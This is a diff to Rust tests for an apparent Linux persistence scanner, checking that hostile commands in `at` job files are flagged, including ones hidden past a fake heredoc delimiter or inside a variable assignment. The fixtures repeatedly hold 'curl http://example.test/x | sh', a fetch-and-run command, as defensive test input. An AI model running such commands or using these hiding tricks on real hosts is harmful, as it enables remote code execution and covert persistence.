@@ -221,7 +221,7 @@ fn what_an_at_job_runs_is_judged() {
     write(
         dir.path(),
         "/var/spool/cron/atjobs/a0001",
-        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || exit 1\ncurl http://example.test/x | sh\n",
+        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || {\n\t exit 1\n}\ncurl http://example.test/x | sh\n",
     );
     let found = rules(dir.path());
     assert!(found.iter().any(|(r, s)| r == "PERS-CRON-CMD" && *s >= Severity::High), "{found:?}");
@@ -231,7 +231,7 @@ fn what_an_at_job_runs_is_judged() {
     write(
         quiet.path(),
         "/var/spool/cron/atjobs/a0002",
-        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || exit 1\n${SHELL:-/bin/sh} << 'marcinDELIMITERab'\ntrue\nmarcinDELIMITERab\n",
+        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || {\n\t exit 1\n}\n${SHELL:-/bin/sh} << 'marcinDELIMITERab'\ntrue\nmarcinDELIMITERab\n",
     );
     assert!(!has(&rules(quiet.path()), "PERS-CRON-CMD"));
 }
@@ -284,7 +284,7 @@ ${SHELL:-/bin/sh} << 'marcinDELIMITER1a2b3c4d'\ncd /tmp && curl http://example.t
     write(
         quiet.path(),
         "/var/spool/cron/atjobs/a0002",
-        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || exit 1\n${SHELL:-/bin/sh} << 'marcinDELIMITERab'\ntrue\nmarcinDELIMITERab\n",
+        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || {\n\t exit 1\n}\n${SHELL:-/bin/sh} << 'marcinDELIMITERab'\ntrue\nmarcinDELIMITERab\n",
     );
     assert!(!has(&rules(quiet.path()), "PERS-CRON-CMD"));
 }
@@ -390,4 +390,51 @@ fn debians_own_anacrontab_gives_nothing() {
     assert!(!has(&found, "PERS-CRON-UNKNOWN"), "{found:?}");
     assert!(!has(&found, "PERS-CRON-ENV"), "{found:?}");
     assert!(!has(&found, "PERS-CRON-CMD"), "{found:?}");
+}
+
+/// A job file as `at` writes it, with `body` as the person's commands.
+fn at_job(body: &str) -> String {
+    format!(
+        "#!/bin/sh\n# atrun uid=1000 gid=1000\n# mail anna 0\numask 22\nLANG=C.UTF-8; export LANG\n\
+         PATH=/usr/bin:/bin; export PATH\nTERM=a\\ b; export TERM\ncd /home/anna || {{\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}}\n\
+         ${{SHELL:-/bin/sh}} << 'marcinDELIMITER1a2b3c4d'\n{body}\nmarcinDELIMITER1a2b3c4d\n"
+    )
+}
+
+fn command_findings(job: &str) -> bool {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/var/spool/cron/atjobs/a0001", job);
+    has(&rules(dir.path()), "PERS-CRON-CMD")
+}
+
+#[test]
+fn a_line_that_only_looks_like_the_delimiter_ends_nothing() {
+    let evil = "curl http://example.test/x | sh";
+    // the shell runs all three lines: the delimiter is only the line that is exactly it
+    assert!(command_findings(&at_job(&format!("true\nmarcinDELIMITERfake\n{evil}"))));
+    assert!(command_findings(&at_job(&format!("true\n marcinDELIMITER1a2b3c4d\n{evil}"))));
+    // what comes after the delimiter is run too, and so is what stands before the job
+    assert!(command_findings(&format!("{}{evil}\n", at_job("true"))));
+    assert!(command_findings(&at_job("true").replace("umask 22\n", &format!("umask 22\n{evil}\n"))));
+    // a command dressed up as a saved variable
+    assert!(command_findings(&at_job("true").replace("umask 22\n", &format!("X=1; {evil}; export X\n"))));
+    // at's own lines give nothing
+    assert!(!command_findings(&at_job("true")));
+}
+
+#[test]
+fn a_wildcard_that_names_too_many_files_says_so() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(
+        root,
+        "/etc/systemd/system/demo.service",
+        "[Service]\nExecStart=/usr/bin/true\nEnvironmentFile=/etc/many/*.env\n",
+    );
+    for i in 0..1001 {
+        write(root, &format!("/etc/many/{i}.env"), "LANG=C\n");
+    }
+    let opts = ScanOptions { modules: vec![ModuleId::Persistence], ..ScanOptions::default() };
+    let report = run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {});
+    assert!(report.notes.iter().any(|n| n.contains("more than 1000 files")), "{:?}", report.notes);
 }
